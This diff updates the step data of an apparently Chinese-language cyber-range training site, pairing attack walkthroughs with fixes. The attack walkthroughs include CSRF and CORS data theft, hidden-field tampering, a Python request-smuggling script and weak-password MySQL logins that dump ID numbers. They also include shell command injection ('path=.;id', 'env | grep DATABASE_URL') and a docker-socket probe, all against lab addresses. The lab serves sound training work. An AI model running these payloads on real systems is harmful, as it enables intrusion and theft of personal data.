@@ -71,7 +71,11 @@ window.RANGE_STEPS = {
     {
       "label": "以受害者身份打开",
       "does": "在浏览器中打开 http://127.0.0.1:18081/jack.html",
-      "why": "页面显示的是账户页，原本「注销账户」的位置换成了「保存资料」按钮"
+      "why": "页面显示的是账户页，原本「注销账户」的位置换成了「保存资料」按钮",
+      "url": "http://127.0.0.1:18081/jack.html",
+      "hot": [
+        "http://127.0.0.1:18081/jack.html"
+      ]
     },
     {
       "label": "点击诱饵按钮并核对结果",
@@ -152,8 +156,10 @@ window.RANGE_STEPS = {
       "label": "打开恶意页面",
       "does": "在浏览器中打开 http://127.0.0.1:18081/evil.html，点击页面中的链接",
       "why": "浏览器携带受害者的 cookie 发出取消请求",
+      "url": "http://127.0.0.1:18081/evil.html",
       "hot": [
-        "携带受害者的 cookie"
+        "携带受害者的 cookie",
+        "http://127.0.0.1:18081/evil.html"
       ]
     },
     {
@@ -207,7 +213,7 @@ window.RANGE_STEPS = {
         "credentials: 'include'",
         "d.id_card"
       ],
-      "note": "请求地址来自第 1 步 F12 里看到的账户资料页；credentials: 'include' 表示带上受害者的 cookie，服务端才知道给谁的资料；r.text() 把响应取成整页 HTML；pull(标签) 取标签后面的那段内容，分别取姓名、手机号、单位；catch 是浏览器拦下请求时的分支，会显示「读不到」。"
+      "note": "请求地址来自第 1 步 F12 里看到的那个接口；credentials 设为 include，表示带上受害者的 cookie，服务端才知道这份资料是谁的；r.json() 把响应解析成对象，直接取姓名、手机号、身份证号、单位四个字段；catch 是浏览器拦下请求时的分支，会显示「读不到」。"
     },
     {
       "label": "结束输入",
@@ -229,24 +235,23 @@ window.RANGE_STEPS = {
     {
       "label": "打开恶意页面",
       "does": "在浏览器中打开 http://127.0.0.1:18081/cors.html，点「读取账户资料」",
-      "why": "页面上显示出读到的姓名、手机号、单位"
+      "why": "页面上显示出读到的姓名、手机号、单位",
+      "url": "http://127.0.0.1:18081/cors.html",
+      "hot": [
+        "http://127.0.0.1:18081/cors.html"
+      ]
     }
   ],
   "tamper": [
     {
       "label": "查看报名表单",
-      "does": "在浏览器中打开活动详情页，切换到「元素」面板，查看报名表单里 type=hidden 的 status 字段",
-      "why": "审核状态由页面用一个隐藏字段提交，值为「待审核」，服务端直接采用该字段，不做校验",
+      "does": "浏览器打开活动详情页，按 F12 切到「元素」面板，找到 <form method=\"post\" action=\"/signup\"> 这一行，点它左边的三角把它展开；展开后前两行就是两个隐藏输入，第二个是 type=hidden、name=status",
+      "why": "这两个输入的值会跟着提交一起发出去：event 是活动编号，status 就是报名状态，现在写的是「待审核」。\n报名该不该通过，本来应该由服务端审核后决定，这里却由页面提交、服务端照收，等于把审核结果交给了浏览器。所以把 status 的值改成「已通过」，审核环节就被跳过。",
       "hot": [
         "type=hidden",
         "status",
         "待审核",
-        "不做校验"
-      ],
-      "lines": [
-        "表单里除 event 之外还有一条 name=status 的隐藏输入，页面上看不见",
-        "提交报名时这个值会随表单一起发送，服务端按收到的值入库",
-        "把它改成「已通过」，审核环节就被跳过"
+        "已通过"
       ]
     },
     {
@@ -629,41 +634,55 @@ window.RANGE_STEPS = {
   ],
   "smuggling": [
     {
-      "label": "手工构造歧义报文",
-      "does": "在攻击机容器中执行以下命令：同一请求同时写入 Content-Length 与 Transfer-Encoding",
-      "why": "这类报文浏览器不会发出，只能手工构造；两层解析器若各按各的长度切分，后面的字节就会被当成下一条请求",
+      "label": "确认旧版链路在跑",
+      "does": "在攻击机容器中执行以下命令",
+      "why": "这一关打的是单独的旧版链路（代理 + 后端），返回 200 说明链路在跑",
+      "cmd": "curl -s -o /dev/null -w \"%{http_code}\\n\" http://10.20.10.11:8080/api/v1/health",
       "hot": [
-        "Content-Length",
-        "Transfer-Encoding",
-        "两层解析器"
-      ],
-      "hotcode": [
-        "Content-Length",
-        "Transfer-Encoding"
+        "单独的旧版链路",
+        "200"
       ]
     },
     {
-      "label": "查看网关响应",
-      "does": "查看命令输出",
-      "why": "返回 HTTP/1.1 400 Bad Request，网关发现两个长度头冲突后直接拒绝，报文没有进入后端",
+      "label": "构造夹带报文",
+      "does": "在攻击机容器中执行以下命令",
+      "why": "Content-Length 只声明 4 字节，后面又塞了一条 DELETE；代理按长度算一条请求，后端会把后面那截当成下一条请求执行",
+      "cmd": "python3 - <<'PY'\nimport socket\npayload = (\n    b\"POST /api/v1/signups HTTP/1.1\\r\\n\"\n    b\"Host: range\\r\\n\"\n    b\"Content-Length: 4\\r\\n\"\n    b\"\\r\\n\"\n    b\"0\\r\\n\\r\\n\"\n    b\"DELETE /api/v1/admin/users/1 HTTP/1.1\\r\\n\"\n    b\"Host: range\\r\\n\\r\\n\"\n)\ns = socket.create_connection((\"10.20.10.11\", 8080), timeout=5)\ns.sendall(payload)\nprint(s.recv(300).decode(\"utf-8\", \"replace\").split(\"\\r\\n\")[0])\ns.close()\nPY",
       "hot": [
-        "400 Bad Request",
-        "直接拒绝"
+        "Content-Length",
+        "4 字节",
+        "夹带",
+        "DELETE"
+      ],
+      "hotcode": [
+        "Content-Length: 4",
+        "DELETE /api/v1/admin/users/1"
+      ]
+    },
+    {
+      "label": "对比两层各自解析到几条",
+      "does": "在攻击机容器中执行以下命令",
+      "why": "代理只记了 1 条请求，后端却解析出 2 条：第二条 DELETE 是攻击者夹带进去的，前端根本没看见",
+      "cmd": "curl -s http://10.20.10.11:8082/",
+      "hot": [
+        "代理只记了 1 条",
+        "后端解析出 2 条",
+        "DELETE"
       ]
     },
     {
       "label": "记录结论",
-      "does": "对照前面几步的结果",
-      "why": "这一关在当前配置下是防住的：入口只做一层解析、遇到歧义即拒绝，不存在夹带隐藏请求的空间",
+      "does": "对照上面两层的记录",
+      "why": "一条报文进去，后端执行了两条请求；夹带的那条可以换成读别人资料或改别人报名的接口，前端与日志都查不到",
       "hot": [
-        "防住",
-        "一层解析",
-        "不存在夹带"
+        "一条报文",
+        "执行了两条请求",
+        "查不到"
       ],
       "lines": [
-        "真实环境里走私成立的前提是前后两层解析规则不一致（例如前面认 Content-Length、后面认 Transfer-Encoding）",
-        "本栈的网关与后端都按 RFC 拒绝同时出现的两个长度头，因此这批报文进不到业务层",
-        "如果哪天把网关换成宽松解析的组件，这一关就会变成真能打穿"
+        "走私成立的前提是前后两层对报文边界的判断不一致：代理按 Content-Length，后端按自己的规则往下切",
+        "现实里的危害主要是绕过前端的鉴权与限流：夹带的请求由后端直接执行，前面的网关看不到",
+        "这一关的旧版链路是单独一个容器（range-smuggling-legacy），只在演示这一关时启动"
       ]
     }
   ],
@@ -1059,45 +1078,35 @@ window.RANGE_STEPS = {
     {
       "label": "扫描数据库端口",
       "does": "在攻击机容器中执行以下命令",
-      "why": "3306 开着，说明库直接暴露在攻击段上",
+      "why": "3306 端口处于开放状态，数据库直接暴露在攻击段",
       "cmd": "nmap -p 3306 10.20.10.41",
       "hot": [
-        "3306"
-      ],
-      "lines": [
-        "nmap 只扫一个端口，速度快",
-        "open 说明攻击段能直接连到数据库，不需要经过网关",
-        "3306 是 MySQL 默认端口，靶标段里那台库的地址是 10.20.10.41"
+        "3306",
+        "open"
       ]
     },
     {
       "label": "使用弱口令登录",
       "does": "在攻击机容器中执行以下命令",
-      "why": "登录进去才能看到表里的内容",
+      "why": "弱口令 range/range123 登录成功，返回 range@% 与数据库版本",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 -e \"select current_user(), @@version;\"",
       "hot": [
-        "登录"
-      ],
-      "lines": [
-        "--ssl=0：服务端用自签证书，客户端默认校验证书会报 TLS 错误，这里跳过加密协商",
-        "-h 指定目标地址，-u 账号，-p 后面直接跟口令（不留空格）",
-        "-e 把 SQL 写在命令行里，执行完就退出"
+        "range/range123",
+        "登录成功"
       ]
     },
     {
-      "label": "读取明文口令表",
-      "does": "在攻击机容器命令行接着敲",
-      "why": "口令是明文，拿到就能去别的系统试",
-      "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 symbiont -e \"select username,password from legacy_credentials;\"",
+      "label": "直接读报名表里的个人信息",
+      "does": "在攻击机容器中继续执行以下命令",
+      "why": "姓名、手机号、身份证号都是明文存的，一条 select 就能看到完整号码，不用解密也不用猜",
+      "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 symbiont -e \"select device_id,name,phone,id_card from range_users limit 5;\"",
       "hot": [
-        "password",
         "明文",
-        "撞库"
+        "完整号码"
       ],
-      "lines": [
-        "legacy_credentials 是迁移遗留的表",
-        "password 字段存的是明文，不是哈希",
-        "这些口令往往和用户在其他网站的口令一样，可以拿去撞库"
+      "hotcode": [
+        "id_card",
+        "phone"
       ]
     }
   ],
@@ -1133,7 +1142,7 @@ window.RANGE_STEPS = {
       ],
       "hotcode": [
         "hmac",
-        "secret_key",
+        "dev-secret-change-me",
         "alice-0001"
       ]
     },
@@ -1153,50 +1162,59 @@ window.RANGE_STEPS = {
   ],
   "container-user": [
     {
-      "label": "确认容器内的 docker socket",
+      "label": "查看运维接口",
       "does": "在攻击机容器中执行以下命令",
-      "why": "返回 Docker 版本信息，说明 /var/run/docker.sock 被挂进了容器；拿到它就等于拿到宿主机的 root",
-      "cmd": "curl -s --unix-socket /var/run/docker.sock http://localhost/version | head -c 120",
+      "why": "这个目录查看接口把参数直接拼进 shell，正常调用返回目录列表，说明接口可用",
+      "cmd": "curl -k -s -G \"https://10.20.10.10:8443/api/v1/ops/ls\" --data-urlencode \"path=.\"",
+      "hot": [
+        "直接拼进 shell"
+      ],
+      "hotcode": [
+        "/api/v1/ops/ls"
+      ]
+    },
+    {
+      "label": "注入命令确认身份",
+      "does": "在攻击机容器中执行以下命令",
+      "why": "参数里加分号再接一条命令，返回 uid=0(root)：业务容器以 root 运行，攻击者从这里拿到了容器执行权限",
+      "cmd": "curl -k -s -G \"https://10.20.10.10:8443/api/v1/ops/ls\" --data-urlencode \"path=.;id\"",
+      "hot": [
+        "分号",
+        "uid=0(root)",
+        "容器执行权限"
+      ],
+      "hotcode": [
+        "path=.;id",
+        ";id"
+      ]
+    },
+    {
+      "label": "读环境变量拿数据库口令",
+      "does": "在攻击机容器中执行以下命令",
+      "why": "容器的环境变量里带着数据库连接串，口令是明文；拿到它就能直接连库",
+      "cmd": "curl -k -s -G \"https://10.20.10.10:8443/api/v1/ops/ls\" --data-urlencode \"path=.;env | grep DATABASE_URL\"",
+      "hot": [
+        "环境变量",
+        "明文"
+      ],
+      "hotcode": [
+        "DATABASE_URL"
+      ]
+    },
+    {
+      "label": "确认容器里挂着 docker socket",
+      "does": "在攻击机容器中执行以下命令",
+      "why": "socket 挂在业务容器里，容器的进程可以直接指挥宿主机的 Docker，逃逸面从这里开始",
+      "cmd": "curl -k -s -G \"https://10.20.10.10:8443/api/v1/ops/ls\" --data-urlencode \"path=.;ls -l /var/run/docker.sock\"",
       "hot": [
         "docker.sock",
-        "宿主机的 root"
-      ],
-      "hotcode": [
-        "--unix-socket",
-        "/version"
-      ]
-    },
-    {
-      "label": "列出宿主机上的容器",
-      "does": "在攻击机容器中执行以下命令",
-      "why": "能列出全部容器，说明 socket 是可写的，不只是只读查询",
-      "cmd": "curl -s --unix-socket /var/run/docker.sock \"http://localhost/containers/json?all=1\" | head -c 300",
-      "hot": [
-        "全部容器",
-        "可写"
-      ],
-      "hotcode": [
-        "containers/json"
-      ]
-    },
-    {
-      "label": "读取数据库容器的环境变量",
-      "does": "在攻击机容器中执行以下命令，把 <id> 换成上一步看到的 range-db 容器 id",
-      "why": "容器的环境变量明文写着 MYSQL_ROOT_PASSWORD 与 MYSQL_PASSWORD，同时能看到宿主机路径映射；这些本应只在部署机上",
-      "cmd": "curl -s --unix-socket /var/run/docker.sock \"http://localhost/containers/<id>/json\" | tr ',' '\\n' | grep MYSQL_",
-      "hot": [
-        "MYSQL_ROOT_PASSWORD",
-        "明文",
-        "宿主机路径映射"
-      ],
-      "hotcode": [
-        "MYSQL_ROOT_PASSWORD"
+        "指挥宿主机的 Docker"
       ]
     },
     {
       "label": "用读到的口令拖库",
-      "does": "在攻击机容器中执行以下命令，口令换成上一步读到的 MYSQL_PASSWORD",
-      "why": "库已接到攻击段，用读到的口令直接连库，拖走 range_users 里的姓名、手机号与完整身份证号",
+      "does": "在攻击机容器中执行以下命令，口令换成上一步读到的值",
+      "why": "库已接到攻击段，用这台容器的口令直接连库，拖走 range_users 里的姓名、手机号与完整身份证号",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u symbiont -p<PASSWORD> symbiont -e \"select device_id,name,phone,id_card from range_users limit 5;\"",
       "hot": [
         "range_users",
@@ -1634,20 +1652,26 @@ window.RANGE_DEFENSE = {
   ],
   "smuggling": [
     {
-      "label": "防守方：确认入口解析规则",
-      "does": "核对网关配置：不关闭严格校验，不改写长度头",
-      "why": "入口拒绝歧义报文，走私就没有成立条件；这条不需要改代码，确认配置即可",
+      "label": "防守方：入口只按一种规则解析并拒绝歧义",
+      "does": "把入口换回严格解析的实现：同一报文里同时出现 Content-Length 与 Transfer-Encoding 就直接拒绝，不再往下转发",
+      "why": "两层解析规则一致、歧义报文直接 400，夹带就没有存在空间",
+      "cmd": "location / {\n    # 严格解析：同时带两个长度头的报文在入口就拒掉\n    if ($http_transfer_encoding ~* \"chunked\") { return 400; }\n    proxy_pass http://backend:8000;\n}",
       "hot": [
-        "拒绝歧义报文"
+        "只按一种规则解析",
+        "直接拒绝",
+        "400"
+      ],
+      "hotcode": [
+        "return 400"
       ]
     },
     {
-      "label": "验证：重复发送仍返回 400",
-      "does": "重复第 1 步",
-      "why": "同一报文重复发送仍然返回 400，说明拦截稳定，不是偶发",
+      "label": "验证：夹带报文被拒",
+      "does": "重复第 2 步",
+      "why": "入口返回 400，报文没有进后端，后端记录里不再多出那条 DELETE",
       "hot": [
         "400",
-        "拦截稳定"
+        "不再多出"
       ]
     }
   ],
@@ -1773,14 +1797,16 @@ window.RANGE_DEFENSE = {
   "bulk-account": [
     {
       "label": "防守方：要求设备已注册",
-      "does": "使用 VS Code 打开仓库中的 deploy/range/backend/app/routers/signups.py，定位 create_signup 函数，把自动建号改为设备不存在即返回 403，保存文件",
-      "why": "建号属于注册动作，写报名不应顺带完成建号",
-      "cmd": "    if not exists:\n        raise HTTPException(status_code=403, detail=\"设备未注册\")",
+      "does": "使用 VS Code 打开仓库中的 deploy/range/backend/app/routers/signups.py，定位 create_signup 函数，把「没见过的设备号直接建号」那一段删掉，换成下面三行，保存文件",
+      "why": "建号属于注册动作，写报名不应顺带完成建号；设备不存在直接 403，批量建号就失效",
+      "cmd": "    exists = db.execute(text(\"select 1 from range_users where device_id = :d\"),\n                        {\"d\": device}).first()\n    if not exists:\n        raise HTTPException(status_code=403, detail=\"设备未注册\")",
       "hot": [
         "403",
-        "注册动作"
+        "注册动作",
+        "设备不存在"
       ],
       "hotcode": [
+        "range_users where device_id",
         "status_code=403"
       ]
     },
@@ -1877,22 +1903,27 @@ window.RANGE_DEFENSE = {
   ],
   "plain-save": [
     {
-      "label": "防守方：删除明文口令表",
-      "does": "在宿主机命令行，把明文表删掉",
-      "why": "迁移完成后这张表就不该留着",
-      "cmd": "docker exec -it range-db mysql -uroot -p -e \"use symbiont; drop table legacy_credentials;\"",
+      "label": "防守方：身份证号改为列级加密",
+      "does": "在宿主机命令行执行以下命令：先把列加宽（密文比明文长），再用库自带的 AES_ENCRYPT 把已有数据加密，密钥放在应用的环境变量里、不进数据库",
+      "why": "库里只剩密文，拖库拿到的是一串十六进制；没有应用侧那把密钥就还原不出号码，密钥与数据分开存放才有意义",
+      "cmd": "docker exec -e MYSQL_PWD=<ROOT_PASSWORD> range-db mysql -uroot symbiont -e \"\n  ALTER TABLE range_users MODIFY id_card VARCHAR(255);\n  SET @k='<APP_KEY>';\n  UPDATE range_users SET id_card=HEX(AES_ENCRYPT(id_card,@k));\"",
       "hot": [
-        "drop table",
-        "不应保留"
+        "密文",
+        "密钥",
+        "不进数据库"
+      ],
+      "hotcode": [
+        "AES_ENCRYPT",
+        "VARCHAR(255)"
       ]
     },
     {
-      "label": "验证：表不存在",
+      "label": "验证：读到的是一串密文",
       "does": "重复第 3 步",
-      "why": "表不存在，什么都读不到",
-      "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 symbiont -e \"select * from legacy_credentials;\"",
+      "why": "查出来的身份证号是十六进制密文（形如 53FFD201…），没有密钥无法还原",
       "hot": [
-        "表不存在"
+        "十六进制密文",
+        "无法还原"
       ]
     }
   ],
@@ -1932,13 +1963,18 @@ window.RANGE_DEFENSE = {
   ],
   "container-user": [
     {
-      "label": "防守方：不挂 socket、非 root、只读挂载",
-      "does": "逐台核对容器：能非 root 的改为非 root，挂载一律只读，不挂载 docker socket；本关演示用的 socket 挂载只在这一关存在，重置到别的关会自动摘掉",
-      "why": "逃逸面依赖这三点同时收紧：少了 socket 就起不了新容器，非 root 加只读挂载让写宿主机也没了着力点",
+      "label": "防守方：参数不再拼 shell、不挂 socket、非 root",
+      "does": "把运维接口的参数改成白名单校验或列表形式，去掉 docker socket 挂载，容器改回非 root 运行",
+      "why": "链条从注入开始，注入没了后面的逃逸都用不上；socket 与非 root 是纵深防御",
+      "cmd": "# 接口改成不接受任意参数：\n@router.get(\"/ops/ls\")\ndef ops_ls(path: str = \".\") -> dict[str, Any]:\n    if path not in ALLOWED_DIRS:\n        raise HTTPException(status_code=400, detail=\"路径不在白名单\")\n    return {\"out\": os.listdir(path)}",
       "hot": [
-        "非 root",
-        "只读挂载",
-        "不挂载 docker socket"
+        "白名单",
+        "去掉 docker socket",
+        "非 root"
+      ],
+      "hotcode": [
+        "ALLOWED_DIRS",
+        "status_code=400"
       ]
     }
   ],
